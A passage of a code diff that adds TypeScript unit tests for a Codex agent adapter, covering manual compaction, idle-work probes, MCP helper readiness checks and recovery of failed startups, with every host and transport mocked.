@@ -35857,7 +37321,6 @@ describe('Codex native model context overrides', () => {
     expect(startParams.config).toMatchObject({ model_context_window: 500_000, model_auto_compact_token_limit: 450_000 });
     await handle.send({ type: 'user', content: 'hello' });
     const originalSubscription = host.subscribeThread.mock.results[0]!.value;
-    // Native turn completion makes the next send eligible for a settings refresh.
     host.getThreadHandlers()!.turnCompleted?.({ threadId: handle.id, turn: { id: 'budget-turn-1', status: 'completed' } });
     limit = null;
     await handle.send({ type: 'user', content: 'next' });
@@ -35878,4 +37341,1014 @@ describe('Codex native model context overrides', () => {
     expect(params.config?.model_auto_compact_token_limit).toBeUndefined();
     await handle.close();
   });
+});
+
+describe('Codex native manual compaction', () => {
+  async function setup(compactResponse?: () => unknown, consumeEvents = true) {
+    const agent = new CodexAgent(createDeps());
+    const host = installFakeHost(agent, (method) => {
+      if (method === Method.ThreadCompactStart) return compactResponse?.() ?? {};
+      if (method === Method.TurnInterrupt) return {};
+      if (method === Method.TurnStart) return { turn: { id: 'next-user-turn' } };
+      return undefined;
+    });
+    const handle = await agent.startSession({ sessionId: 'manual-compact-test', model: 'gpt-5.4', workingDir: '/repo' });
+    const events: AgentEvent[] = [];
+    if (consumeEvents) void (async () => { for await (const e of handle.events()) events.push(e); })();
+    const handlers = host.getThreadHandlers()!;
+    const started = () => handlers.turnStarted!({ threadId: handle.id, turn: { id: 'manual-turn', status: 'inProgress' } });
+    const completed = (status = 'completed', error?: { message: string }) => handlers.turnCompleted!({ threadId: handle.id, turn: { id: 'manual-turn', status, error } });
+    const boundary = () => handlers.itemCompleted!({ threadId: handle.id, turnId: 'manual-turn', item: { id: 'manual-boundary', type: 'contextCompaction' } });
+    return { agent, host, handle, events, handlers, started, completed, boundary };
+  }
+
+  it('waits beyond the ACK, emits a manual boundary and releases the session for the next send', async () => {
+    const { agent, host, handle, events, started, boundary, completed } = await setup();
+    expect(agent.capabilities.manualCompact?.supported).toBe(true);
+    let resolved = false;
+    const result = handle.compactSession!().then(value => { resolved = true; return value; });
+    await Promise.resolve();
+    expect(resolved).toBe(false);
+    expect(handle.hasPendingHostOperation?.()).toBe(true);
+    expect(handle.isTurnRunning?.()).toBe(true);
+    await waitForExpectation(() => expect(events.some(e => e.type === 'status' && e.data.isRunning === true)).toBe(true));
+    const startingStatus = events.find(e => e.type === 'status' && e.data.isRunning === true);
+    expect(startingStatus?.turnScope).not.toBe('background');
+    expect(startingStatus?.data).toMatchObject({ manualCompact: true });
+    expect(host.request).toHaveBeenCalledWith(Method.ThreadCompactStart, { threadId: handle.id });
+    await expect(handle.send({ type: 'user', content: 'do not race' })).rejects.toThrow('compacting');
+    await expect(handle.compactSession!()).rejects.toThrow('active');
+    started();
+    host.getThreadHandlers()!.itemStarted!({
+      threadId: handle.id, turnId: 'manual-turn', item: { id: 'manual-boundary', type: 'contextCompaction' },
+    });
+    boundary();
+    await waitForExpectation(() => {
+      const statuses = events.filter(e => e.type === 'status' && e.data.isRunning === true);
+      expect(statuses.length).toBeGreaterThan(1);
+      expect(statuses.every(e => e.data.manualCompact === true)).toBe(true);
+    });
+    expect(resolved).toBe(false);
+    completed();
+    await expect(result).resolves.toEqual({ tokensBefore: 0, estimatedTokensAfter: undefined });
+    await waitForExpectation(() => expect(events.filter(e => e.type === 'compact_boundary')).toHaveLength(1));
+    expect(events.find(e => e.type === 'compact_boundary')?.data).toMatchObject({ trigger: 'manual' });
+    expect(handle.hasPendingHostOperation?.()).toBe(false);
+    expect(handle.isTurnRunning?.()).toBe(false);
+    await handle.send({ type: 'user', content: 'continue' });
+    expect(host.request.mock.calls.filter(([m]) => m === Method.TurnStart)).toHaveLength(1);
+    await handle.close();
+  });
+
+  it('reports Codex compact instructions as unsupported before sending a native request', async () => {
+    const { handle, host } = await setup();
+    try {
+      await expect(handle.compactSession!('Keep decisions')).rejects.toMatchObject({ code: 'UNSUPPORTED_CAPABILITY' });
+      expect(host.request.mock.calls.some(([method]) => method === Method.ThreadCompactStart)).toBe(false);
+    } finally {
+      await handle.close();
+    }
+  });
+
+  it('reports an empty native compact as a no-op, not success', async () => {
+    const { handle, started, completed } = await setup();
+    const result = handle.compactSession!();
+    started(); completed();
+    await expect(result).resolves.toEqual({ noop: true });
+    await handle.close();
+  });
+
+  it('releases the bridge instance when a failed compact ends the session internally', async () => {
+    const closeCodexMcpSessionInstance = vi.fn();
+    const agent = new CodexAgent(createDeps({}, { closeCodexMcpSessionInstance }));
+    installFakeHost(agent, (method) => {
+      if (method === Method.ThreadCompactStart) throw new Error('compact admission failed');
+      return undefined;
+    });
+    const handle = await agent.startSession({
+      sessionId: 'compact-bridge-release',
+      sessionInstanceId: 'instance-compact-bridge-release',
+      model: 'gpt-5.4',
+      workingDir: '/repo',
+    });
+    const ended = (async () => { for await (const _event of handle.events()) { } })();
+    await expect(handle.compactSession!()).rejects.toThrow('compact admission failed');
+    await ended;
+    expect(closeCodexMcpSessionInstance).toHaveBeenCalledExactlyOnceWith('instance-compact-bridge-release');
+    await handle.close();
+    expect(closeCodexMcpSessionInstance).toHaveBeenCalledTimes(1);
+  });
+
+  it('refreshes context from the native zero-cost compact frame with unchanged billing totals', async () => {
+    const { handle, handlers, events, started, boundary, completed } = await setup();
+    const total = { inputTokens: 4000, cachedInputTokens: 0, outputTokens: 50, reasoningOutputTokens: 0, totalTokens: 4050 };
+    handlers.tokenUsageUpdated!({ threadId: handle.id, turnId: 'previous-turn',
+      tokenUsage: { last: total, total, modelContextWindow: 500000 } });
+    const result = handle.compactSession!();
+    started();
+    handlers.tokenUsageUpdated!({ threadId: handle.id, turnId: 'manual-turn', tokenUsage: {
+      total, modelContextWindow: 500000,
+      last: { inputTokens: 0, cachedInputTokens: 0, outputTokens: 0, reasoningOutputTokens: 0, totalTokens: 1200 },
+    } });
+    boundary(); completed();
+    await expect(result).resolves.toEqual({ tokensBefore: 4000, estimatedTokensAfter: 1200 });
+    await waitForExpectation(() => expect(events.some(e => e.type === 'status' && e.data.contextTokens === 1200 && e.data.isRunning === false)).toBe(true));
+    expect(events.find(e => e.type === 'compact_boundary')?.turnScope).toBe('background');
+    await handle.close();
+  });
+
+  it('protects a Session send reservation before the native turn has started', async () => {
+    const { agent, handle, host } = await setup(undefined, false);
+    const session = new Session({ id: 'manual-compact-test', agentKind: 'codex', workDir: '/repo',
+      handle, capabilities: agent.capabilities, logger: createNoopLogger(), turnStallMs: 0 });
+    let release!: () => void;
+    const preparation = new Promise<void>(resolve => { release = resolve; });
+    const sending = session.send('pending input', { afterTurnReserved: () => preparation });
+    await expect(session.compactSession()).rejects.toThrow('reserved');
+    expect(host.request.mock.calls.some(([m]) => m === Method.ThreadCompactStart)).toBe(false);
+    release();
+    await sending;
+    await session.close();
+  });
+
+  it('retires a previous Stop check while preserving bounded recovery for a Stop on the compact', async () => {
+    const { agent, handle, handlers, started } = await setup(undefined, false);
+    const session = new Session({ id: 'manual-compact-test', agentKind: 'codex', workDir: '/repo',
+      handle, capabilities: agent.capabilities, logger: createNoopLogger(), turnStallMs: 0 });
+    session.onEvent(() => {});
+    vi.useFakeTimers();
+    try {
+      await session.send('previous turn');
+      await session.abort();
+      handlers.turnCompleted!({ threadId: handle.id,
+        turn: { id: 'next-user-turn', status: 'interrupted' } });
+      await vi.advanceTimersByTimeAsync(0);
+      const generation = session.getTurnGeneration();
+      await vi.advanceTimersByTimeAsync(MANUAL_ABORT_RECOVERY_GRACE_MS / 2);
+      const compact = session.compactSession();
+      const failure = expect(compact).rejects.toThrow('closed');
+      started();
+      expect(session.getTurnGeneration()).toBe(generation);
+      await vi.advanceTimersByTimeAsync(MANUAL_ABORT_RECOVERY_GRACE_MS / 2 + 1);
+      expect(session.getStatus()).toBe('active');
+      expect(handle.hasPendingHostOperation?.()).toBe(true);
+
+      await session.abort();
+      await expect(session.compactSession()).rejects.toMatchObject({ code: 'SESSION_RUNNING' });
+      await vi.advanceTimersByTimeAsync(MANUAL_ABORT_RECOVERY_GRACE_MS + 1);
+      await failure;
+      expect(session.getStatus()).toBe('closed');
+    } finally {
+      vi.useRealTimers();
+      await session.close();
+    }
+  });
+
+  it('rejects failed compaction without rollover or replay and permits another send', async () => {
+    const { handle, host, events, handlers, started, completed } = await setup();
+    const result = handle.compactSession!();
+    const failed = expect(result).rejects.toThrow('invalid_encrypted_content');
+    started();
+    const error = { message: 'Error running remote compact task: invalid_encrypted_content' };
+    handlers.error!({ threadId: handle.id, turnId: 'manual-turn', willRetry: false, error });
+    completed('failed', error);
+    await failed;
+    expect(events.some(e => e.type === 'error' || e.type === 'done')).toBe(false);
+    expect(host.request.mock.calls.some(([m]) => m === Method.TurnStart || m === Method.ThreadFork)).toBe(false);
+    await handle.send({ type: 'user', content: 'continue after failure' });
+    expect(handle.isTurnRunning?.()).toBe(true);
+    await handle.close();
+  });
+
+  it('interrupts a compact stopped before its native turn id arrives', async () => {
+    const { handle, host, started, completed } = await setup();
+    const result = handle.compactSession!();
+    const stopped = expect(result).rejects.toThrow('interrupted');
+    await handle.abort();
+    expect(handle.isTurnRunning?.()).toBe(true);
+    started();
+    expect(host.request).toHaveBeenCalledWith(Method.TurnInterrupt, { threadId: handle.id, turnId: 'manual-turn' });
+    completed('interrupted');
+    await stopped;
+    expect(handle.isTurnRunning?.()).toBe(false);
+    await handle.close();
+  });
+
+  it('settles transport loss and close while waiting for the native terminal', async () => {
+    for (const transportLoss of [false, true]) {
+      const { handle, handlers, started } = await setup();
+      const result = handle.compactSession!();
+      const failure = expect(result).rejects.toThrow(transportLoss ? 'disconnected' : 'closed');
+      started();
+      if (transportLoss) handlers.error!({ scope: 'transport', turnId: '', error: { message: 'disconnected' }, willRetry: false });
+      else await handle.close();
+      await failure;
+      expect(handle.hasPendingHostOperation?.()).toBe(false);
+      await handle.close();
+    }
+  });
+
+  it('surfaces unsupported daemons and does not submit a synthetic user prompt', async () => {
+    const { handle, host } = await setup(() => { throw Object.assign(new Error('Method not found'), { code: -32601 }); });
+    await expect(handle.compactSession!()).rejects.toThrow('Method not found');
+    expect(host.request.mock.calls.some(([m]) => m === Method.TurnStart)).toBe(false);
+    await handle.close();
+  });
+
+  it('keeps authoritative completion when the ACK arrives late', async () => {
+    let rejectAck!: (error: Error) => void;
+    const ack = new Promise((_, reject) => { rejectAck = reject; });
+    const { handle, started, boundary, completed } = await setup(() => ack);
+    const result = handle.compactSession!();
+    started(); boundary(); completed();
+    await expect(result).resolves.toEqual({ tokensBefore: 0, estimatedTokensAfter: undefined });
+    rejectAck(new Error('late ACK timeout'));
+    await Promise.resolve();
+    await handle.send({ type: 'user', content: 'continue' });
+    expect(handle.isTurnRunning?.()).toBe(true);
+    await handle.close();
+  });
+
+  it('bounds a missing native terminal and retires the uncertain handle', async () => {
+    const { handle, started } = await setup();
+    vi.useFakeTimers();
+    try {
+      const result = handle.compactSession!();
+      const failure = expect(result).rejects.toThrow('timed out');
+      started();
+      await vi.advanceTimersByTimeAsync(10 * 60_000);
+      await failure;
+      expect(handle.hasPendingHostOperation?.()).toBe(false);
+      await expect(handle.compactSession!()).rejects.toThrow('closed');
+    } finally {
+      vi.useRealTimers();
+      await handle.close();
+    }
+  });
+});
+
+describe('Codex idle reclamation probe', () => {
+  async function setup(terminals: () => unknown) {
+    const agent = new CodexAgent(createDeps());
+    const host = installFakeHost(agent, (method) => {
+      if (method === Method.TurnStart) return { turn: { id: 'turn-1' } };
+      if (method === Method.ThreadBackgroundTerminalsList) return terminals();
+      return undefined;
+    });
+    const handle = await agent.startSession({ sessionId: 'idle-probe', model: 'gpt-5.4', workingDir: '/repo' });
+    void (async () => { for await (const _ of handle.events()) { } })();
+    return { host, handle };
+  }
+
+  it('reports idle only when the thread has no live terminals or native children', async () => {
+    let listed: unknown = { data: [], nextCursor: null };
+    const { host, handle } = await setup(() => listed);
+    await expect(handle.hasLiveBackgroundWork!()).resolves.toBe(false);
+    expect(host.request).toHaveBeenCalledWith(Method.ThreadBackgroundTerminalsList,
+      { threadId: handle.id, limit: 1 }, expect.objectContaining({ timeoutMs: expect.any(Number) }));
+    listed = { data: [{ itemId: 'dev-server', processId: '7' }], nextCursor: null };
+    await expect(handle.hasLiveBackgroundWork!()).resolves.toBe(true);
+    listed = {};
+    await expect(handle.hasLiveBackgroundWork!()).resolves.toBe(true);
+
+    listed = { data: [], nextCursor: null };
+    await handle.send({ type: 'user', content: 'Start a child' });
+    const h = host.getThreadHandlers()!;
+    h.turnStarted!({ threadId: handle.id, turn: { id: 'turn-1', status: 'inProgress' } });
+    h.itemStarted!({ threadId: handle.id, turnId: 'turn-1', item: {
+      type: 'collabAgentToolCall', id: 'spawn-child', tool: 'spawnAgent', status: 'inProgress',
+      senderThreadId: handle.id, receiverThreadIds: ['child-thread'], prompt: 'Keep working', agentsStates: {},
+    } });
+    h.turnCompleted!({ threadId: handle.id, turn: { id: 'turn-1', status: 'completed' } });
+    await waitForExpectation(() => expect(handle.isTurnRunning?.()).toBe(false));
+    await expect(handle.hasLiveBackgroundWork!()).resolves.toBe(true);
+    await handle.close();
+    await expect(handle.hasLiveBackgroundWork!()).resolves.toBe(false);
+  });
+
+  it('surfaces a failed terminal probe so Session keeps the runtime', async () => {
+    const { handle } = await setup(() => { throw new Error('method not found'); });
+    await expect(handle.hasLiveBackgroundWork!()).rejects.toThrow('method not found');
+    await handle.close();
+  });
+});
+
+
+describe('expected Cindy helper readiness', () => {
+  it.each([false, true])('reports a missing helper on startup (resume=%s)', async (resume) => {
+    const agent = new CodexAgent(createDeps());
+    const host = installFakeHost(agent, method => method === Method.McpServerStatusList
+      ? { data: [{ name: 'cindy_docs', tools: { list_tools: {}, call_tool: {} } }], nextCursor: null }
+      : undefined, { buildSessionMcpConfig: () => ({
+        'mcp_servers.cindy_helper.url': 'http://127.0.0.1:47100/mcp/cindy_helper',
+      }) });
+    const handle = await agent.startSession({ sessionId: 'helper-check', sessionInstanceId: 'helper-instance',
+      workingDir: '/repo', model: 'gpt-5.4',
+      ...(resume ? { resumeSessionId: 'aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee' } : {}),
+    });
+    await handle.close();
+    const events = [];
+    for await (const event of handle.events()) events.push(event);
+    expect(events).toEqual(expect.arrayContaining([expect.objectContaining({ type: 'error', data: expect.objectContaining({
+      code: 'CINDY_EXPECTED_HELPER_UNAVAILABLE', message: expect.stringContaining('cindy_helper'), isTerminal: false,
+    }) })]));
+    expect(host.request.mock.calls.filter(([method]) => method === Method.McpServerStatusList).map(call => call.slice(0, 2))).toEqual([
+      [Method.McpServerStatusList, expect.objectContaining({ threadId: resume ? 'resume-thread-id' : 'start-thread-id' })],
+    ]);
+    expect(events).toEqual(expect.arrayContaining([expect.objectContaining({
+      type: 'text', standaloneText: true, data: expect.objectContaining({ code: 'CINDY_EXPECTED_HELPER_UNAVAILABLE', text: expect.stringContaining('cindy_helper') }),
+    })]));
+    expect(host.request.mock.calls.some(([method]) => method === Method.TurnStart)).toBe(false);
+    await agent.dispose();
+  });
+});
+
+describe('expected helper normal and failure boundaries', () => {
+  it.each(['healthy', 'disabled', 'absent', 'partial', 'no-tools', 'probe-error'] as const)(
+    'preserves task startup and distinguishes %s', async (mode) => {
+      const { logger, warn } = createLoggerSpy();
+      const agent = new CodexAgent(createDeps({}, { logger }));
+      const host = installFakeHost(agent, method => {
+        if (method !== Method.McpServerStatusList) return undefined;
+        if (mode === 'probe-error') throw new Error('sensitive transport details');
+        return { data: [{ name: 'cindy_helper', tools: mode === 'healthy'
+          ? { list_tools: {}, call_tool: {} } : mode === 'partial' ? { list_tools: {} } : {} }], nextCursor: null };
+      }, { buildSessionMcpConfig: () => mode === 'absent' ? {} : ({
+        'mcp_servers.cindy_helper.command': 'synthetic-helper',
+        ...(mode === 'disabled' ? { 'mcp_servers.cindy_helper.enabled': false } : {}),
+      }) });
+      const handle = await agent.startSession({ sessionId: 'helper-boundaries',
+        workingDir: '/repo', model: 'gpt-5.4' });
+      await handle.close();
+      const events = [];
+      for await (const event of handle.events()) events.push(event);
+      const expectedNotices = ['partial', 'no-tools'].includes(mode) ? 1 : 0;
+      expect(events.filter(event => event.type === 'error')).toHaveLength(expectedNotices);
+      expect(events.filter(event => event.standaloneText)).toHaveLength(expectedNotices);
+      if (mode === 'probe-error') {
+        expect(warn).toHaveBeenCalledWith('Codex expected helper readiness check failed', { threadId: handle.id, state: 'unverified' });
+        expect(JSON.stringify(warn.mock.calls)).not.toContain('sensitive transport details');
+      }
+      expect(host.request.mock.calls.filter(([method]) => method === Method.McpServerStatusList))
+        .toHaveLength(['disabled', 'absent'].includes(mode) ? 0 : 1);
+      await agent.dispose();
+    });
+});
+
+
+describe('unpublished Codex runtime cleanup', () => {
+  it.each([{ withPeer: false, fallback: false }, { withPeer: true, fallback: false }, { withPeer: true, fallback: true }])(
+    'retires uncertain startup only after peer=$withPeer is absent (fresh fallback=$fallback)', async ({ withPeer, fallback }) => {
+    const id = 'aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee';
+    MockCodexTransport.onCreate = transport => transport.setMockResponse(Method.ThreadResume,
+      fallback ? { error: { code: -32600, message: `no rollout found for thread id ${id}` } }
+        : { result: { thread: { id }, model: 'gpt-5.4' } });
+    const agent = new CodexAgent(createDeps());
+    const peer = await agent.startSession({ sessionId: 'uncertain-peer', model: 'gpt-5.4', workingDir: '/repo' });
+    if (!withPeer) await peer.close();
+    const transport = createdTransports[0];
+    const host = [...(agent as unknown as { hosts: Map<string, AppServerHost> }).hosts.values()][0]!;
+    const uncertainMethod = fallback ? Method.ThreadStart : Method.ThreadResume;
+    const request = host.request.bind(host);
+    vi.spyOn(host, 'request').mockImplementation((method, params, options) => request(method, params,
+      method === uncertainMethod ? { ...options, timeoutMs: 10 } : options));
+    const write = transport.writeLine.bind(transport);
+    let written = false;
+    vi.spyOn(transport, 'writeLine').mockImplementation(async line => {
+      if (JSON.parse(line).method === uncertainMethod) { written = true; transport.lines.push(line); return; }
+      await write(line);
+    });
+    vi.useFakeTimers();
+    try {
+      const startup = agent.startSession({ sessionId: 'uncertain-task', resumeSessionId: id,
+        model: 'gpt-5.4', workingDir: '/repo' }).catch(error => error);
+      await vi.waitFor(() => expect(written).toBe(true));
+      await vi.advanceTimersByTimeAsync(20);
+      const failure = await startup;
+      expect(failure).toBeInstanceOf(withPeer ? AgentStartupCleanupPendingError : AgentStartupResourcesReleasedError);
+      if (withPeer) {
+        expect(transport.closed).toBe(false);
+        if (!fallback) {
+          const blocked = await agent.startSession({ sessionId: 'uncertain-reopen-attempt', resumeSessionId: id,
+            model: 'gpt-5.4', workingDir: '/repo' }).catch(error => error);
+          expect(blocked).toBeInstanceOf(AgentStartupResourcesReleasedError);
+          expect(blocked).not.toBeInstanceOf(AgentStartupStoppedError);
+          expect(transport.closed).toBe(false);
+        }
+        await peer.send({ type: 'user', content: 'healthy task still works' });
+        await peer.close();
+        await failure.retryCleanup();
+        await failure.whenStopped;
+      }
+      expect(transport.closed).toBe(true);
+      vi.useRealTimers();
+      const reopened = await agent.startSession({ sessionId: 'uncertain-task', resumeSessionId: id,
+        model: 'gpt-5.4', workingDir: '/repo' });
+      if (!fallback) expect(reopened.id).toBe(id);
+      else expect(reopened.id).not.toBe(id);
+      await reopened.close();
+    } finally { vi.useRealTimers(); await agent.dispose(); }
+  });
+
+  it.each(['released', 'cleanup-failed'] as const)('recovers a post-resume startup failure with %s resources', async outcome => {
+    const id = 'aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee';
+    let failLocation = true;
+    MockCodexTransport.onCreate = transport => {
+      transport.setMockResponse(Method.ThreadResume, { result: { thread: { id, path: '/history/fixture.jsonl' }, model: 'gpt-5.4' } });
+      if (outcome === 'cleanup-failed') transport.setMockResponse(Method.ThreadUnsubscribe,
+        { error: { code: -32000, message: 'fixture cleanup rejected' } });
+    };
+    const agent = new CodexAgent(createDeps({}, { recordCodexThreadLocation: async () => {
+      if (failLocation) throw new Error('fixture location write failed');
+    } }));
+    try {
+      const peer = await agent.startSession({ sessionId: 'healthy-cleanup-peer', model: 'gpt-5.4', workingDir: '/repo' });
+      const failure = await agent.startSession({ sessionId: 'unpublished-task', resumeSessionId: id,
+        model: 'gpt-5.4', workingDir: '/repo' }).catch(error => error);
+      expect(failure).toBeInstanceOf(outcome === 'released' ? AgentStartupResourcesReleasedError : AgentStartupCleanupPendingError);
+      const transport = createdTransports[0];
+      expect(transport.closed).toBe(false);
+      expect(transport.lines.map(line => JSON.parse(line)).filter(msg => msg.method === Method.ThreadUnsubscribe))
+        .toContainEqual(expect.objectContaining({ params: { threadId: id } }));
+      transport.setMockResponse(Method.ThreadUnsubscribe, { result: { status: 'unsubscribed' } });
+      failLocation = false;
+      const replacement = await agent.startSession({ sessionId: 'unpublished-task', resumeSessionId: id,
+        model: 'gpt-5.4', workingDir: '/repo' });
+      if (outcome === 'cleanup-failed') await failure.whenStopped;
+      expect(replacement.id).toBe(id);
+      expect(transport.closed).toBe(false);
+      await replacement.close();
+      await peer.close();
+    } finally { await agent.dispose(); }
+  });
+  it('reports a failed close and retries its thread without retiring a healthy peer', async () => {
+    const agent = new CodexAgent(createDeps());
+    try {
+      const peer = await agent.startSession({ sessionId: 'live-peer', model: 'gpt-5.4', workingDir: '/repo' });
+      const task = await agent.startSession({ sessionId: 'closing-task', model: 'gpt-5.4', workingDir: '/repo' });
+      const transport = createdTransports[0];
+      transport.setMockResponse(Method.ThreadUnsubscribe, { error: { code: -32000, message: 'fixture close rejected' } });
+      await expect(task.close()).rejects.toThrow('cleanup remains unconfirmed');
+      expect(transport.closed).toBe(false);
+      transport.setMockResponse(Method.ThreadUnsubscribe, { result: { status: 'unsubscribed' } });
+      await task.close();
+      expect(transport.closed).toBe(false);
+      await peer.close();
+    } finally { await agent.dispose(); }
+  });
+});
+
+describe.each(['cindy_helper', 'cindy'])('failed expected %s recovery', serverName => {
+  const threadId = 'aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee';
+  async function setup(state: string | null | (() => string | null), background: () => Promise<unknown> = async () => ({ data: [], nextCursor: null }), recover = true) {
+    const agent = new CodexAgent(createDeps());
+    let resumes = 0;
+    const host = installFakeHost(agent, (method, params) => {
+      if (method === Method.ThreadResume) {
+        resumes++;
+        return { thread: { id: threadId }, model: 'gpt-5.4' };
+      }
+      if (method === Method.ThreadBackgroundTerminalsList) return background();
+      if (method === Method.McpServerStatusList) {
+        if ((params as { serverName?: string }).serverName === 'cindy_helper' && serverName === 'cindy') {
+          return { data: [{ name: 'cindy_helper', runtimeStatus: 'connected', tools: { list_tools: {}, call_tool: {} } }], nextCursor: null };
+        }
+        return { data: [
+          { name: serverName, runtimeStatus: resumes > 1 && recover ? 'connected' : typeof state === 'function' ? state() : state,
+            tools: serverName === 'cindy' ? { ghost_info: {}, ghost_call: {} } : { list_tools: {}, call_tool: {} } },
+        ], nextCursor: null };
+      }
+      if (method === Method.TurnStart) return { turn: { id: 'helper-turn' } };
+      return undefined;
+    }, { buildSessionMcpConfig: () => ({
+      ...(serverName === 'cindy' ? { 'mcp_servers.cindy_helper.command': 'healthy-helper' } : {}),
+      [`mcp_servers.${serverName}.command`]: 'fixture-gateway',
+    }) });
+    const handle = await agent.startSession({ sessionId: 'helper-recovery', sessionInstanceId: 'helper-instance',
+      resumeSessionId: threadId, model: 'gpt-5.4', workingDir: '/repo' });
+    return { agent, host, handle };
+  }
+  it.each(['connected', 'failed'] as const)('rechecks an inconclusive probe and reports only a confirmed failure (%s)', async state => {
+    let checks = 0;
+    const { agent, host, handle } = await setup(() => {
+      if (checks++ === 0) throw new Error('fixture transient status failure');
+      return state;
+    });
+    try {
+      await handle.send({ type: 'user', content: 'retry after service returned' });
+      expect(checks).toBe(2);
+      expect(host.request.mock.calls.filter(([method]) => method === Method.ThreadResume)).toHaveLength(state === 'failed' ? 2 : 1);
+      expect(host.request.mock.calls.filter(([method]) => method === Method.TurnStart)).toHaveLength(1);
+      await handle.close();
+      const events = [];
+      for await (const event of handle.events()) events.push(event);
+      const notices = events.filter(event => event.type === 'error' || event.standaloneText);
+      const unavailable = { code: 'CINDY_EXPECTED_HELPER_UNAVAILABLE' };
+      expect(notices).toMatchObject(state === 'failed' && serverName === 'cindy_helper' ? [
+        { type: 'error', data: unavailable },
+        { type: 'text', standaloneText: true, data: unavailable },
+      ] : []);
+    } finally { await agent.dispose(); }
+  });
+
+  it('cold-resumes the intact thread once before dispatching the pending input', async () => {
+    const { agent, host, handle } = await setup('failed');
+    await handle.send({ type: 'user', content: 'continue the same task' });
+    expect(handle.id).toBe(threadId);
+    expect(host.request.mock.calls.filter(([method]) => method === Method.ThreadResume)).toHaveLength(2);
+    const sends = host.request.mock.calls.filter(([method]) => method === Method.TurnStart);
+    const resumeOptions = (host.request.mock.calls as unknown[][]).filter(([method]) => method === Method.ThreadResume)
+      .map(call => call[2] as { threadOwner: object });
+    expect(resumeOptions[0].threadOwner).toBeDefined();
+    expect(resumeOptions[1].threadOwner).toBe(resumeOptions[0].threadOwner);
+    expect((host.subscribeThread.mock.calls as unknown[][]).every(call => call[2] === resumeOptions[0].threadOwner)).toBe(true);
+    expect(sends).toHaveLength(1);
+    expect(sends[0][1]).toMatchObject({ threadId, input: [{ type: 'text', text: 'continue the same task' }] });
+    expect(host.retire).not.toHaveBeenCalled();
+    expect((await handle.readMcpServerTools?.(serverName))?.state).toBe('connected');
+    await handle.close();
+    await agent.dispose();
+  });
+  it('rechecks a null runtime before recovering a later confirmed failure', async () => {
+    let state: string | null = null;
+    const { agent, host, handle } = await setup(() => state);
+    await handle.send({ type: 'user', content: 'wait for startup' });
+    expect(host.request.mock.calls.filter(([m]) => m === Method.ThreadResume)).toHaveLength(1);
+    expect(host.request.mock.calls.some(([m]) => m === Method.ThreadBackgroundTerminalsList)).toBe(false);
+    host.getThreadHandlers()?.turnCompleted?.({ threadId, turn: { id: 'helper-turn', status: 'completed' } });
+    state = 'failed';
+    await handle.send({ type: 'user', content: 'recover the failed helper' });
+    expect(host.request.mock.calls.filter(([m]) => m === Method.ThreadResume)).toHaveLength(2);
+    expect(host.request.mock.calls.filter(([m]) => m === Method.TurnStart)).toHaveLength(2);
+    expect((await handle.readMcpServerTools?.(serverName))?.state).toBe('connected');
+    await handle.close();
+    await agent.dispose();
+  });
+  it.each(['connected', 'starting', 'authenticationRequired', 'disabled', 'cancelled', 'unknown'])(
+    'does not cold-resume a %s client', async state => {
+      const { agent, host, handle } = await setup(state);
+      await handle.send({ type: 'user', content: 'continue' });
+      expect(host.request.mock.calls.filter(([method]) => method === Method.ThreadResume)).toHaveLength(1);
+      expect(host.request.mock.calls.some(([method]) => method === Method.ThreadBackgroundTerminalsList)).toBe(false);
+      await handle.close();
+      await agent.dispose();
+    });
+  it.each(['busy', 'unknown'] as const)('keeps %s native background work alive', async state => {
+    const { agent, host, handle } = await setup('failed', async () => state === 'busy' ? { data: [{}] } : {});
+    await handle.send({ type: 'user', content: 'continue' });
+    expect(host.request.mock.calls.filter(([method]) => method === Method.ThreadResume)).toHaveLength(1);
+    expect(host.unsubscribeThread).not.toHaveBeenCalled();
+    await handle.close();
+    await agent.dispose();
+  });
+  it.each(['abort', 'close', 'account-retired', 'config-revoked'] as const)('does not recover after %s during its background-work check', async action => {
+    let resolve!: (value: unknown) => void;
+    const background = new Promise<unknown>(r => { resolve = r; });
+    const { agent, host, handle } = await setup('failed', () => background);
+    const send = handle.send({ type: 'user', content: 'do not dispatch', }, { throwOnStartFailure: true });
+    const rejected = expect(send).rejects.toThrow();
+    await waitForExpectation(() => expect(host.request.mock.calls.some(([m]) => m === Method.ThreadBackgroundTerminalsList)).toBe(true));
+    if (action === 'account-retired') host.getThreadHandlers()?.hostForcedRetire?.({ reason: 'account switched' });
+    else if (action === 'config-revoked') host.getSessionMcpConfig.mockReturnValue({ [`mcp_servers.${serverName}.enabled`]: false });
+    else await handle[action]();
+    resolve({ data: [] });
+    await rejected;
+    expect(host.request.mock.calls.filter(([method]) => method === Method.ThreadResume)).toHaveLength(1);
+    expect(host.request.mock.calls.some(([method]) => method === Method.TurnStart)).toBe(false);
+    await handle.close();
+    await agent.dispose();
+  });
+  it('coalesces simultaneous recovery requests for the same handle', async () => {
+    let resolve!: (value: unknown) => void;
+    const background = new Promise<unknown>(r => { resolve = r; });
+    const { agent, host, handle } = await setup('failed', () => background);
+    const first = handle.send({ type: 'user', content: 'first input' });
+    await waitForExpectation(() => expect(host.request.mock.calls.some(([m]) => m === Method.ThreadBackgroundTerminalsList)).toBe(true));
+    const second = handle.send({ type: 'user', content: 'second input' });
+    resolve({ data: [] });
+    await Promise.all([first, second]);
+    expect(host.request.mock.calls.filter(([method]) => method === Method.ThreadResume)).toHaveLength(2);
+    await handle.close();
+    await agent.dispose();
+  });
+  it.each(['status', 'background'] as const)('accepts an immediate Session retry after Stop during the %s probe', async stage => {
+    let release!: (value: unknown) => void;
+    const probe = new Promise<unknown>(resolve => { release = resolve; });
+    const { agent, host, handle } = await setup('failed');
+    const request = host.request.getMockImplementation()!;
+    const methodToBlock = stage === 'status' ? Method.McpServerStatusList : Method.ThreadBackgroundTerminalsList;
+    let blocked = false;
+    host.request.mockImplementation((method, params) => {
+      if (method === methodToBlock && !blocked) { blocked = true; return probe; }
+      return request(method, params);
+    });
+    const session = new Session({ id: 'helper-recovery', agentKind: 'codex', workDir: '/repo',
+      handle, capabilities: agent.capabilities, logger: createNoopLogger(), turnStallMs: 0 });
+    session.onEvent(() => {});
+    const first = session.send('cancel this input').catch(() => {});
+    await waitForExpectation(() => expect(blocked).toBe(true));
+    await session.abort();
+    await expect(session.send('retry immediately')).resolves.toEqual({ accepted: true });
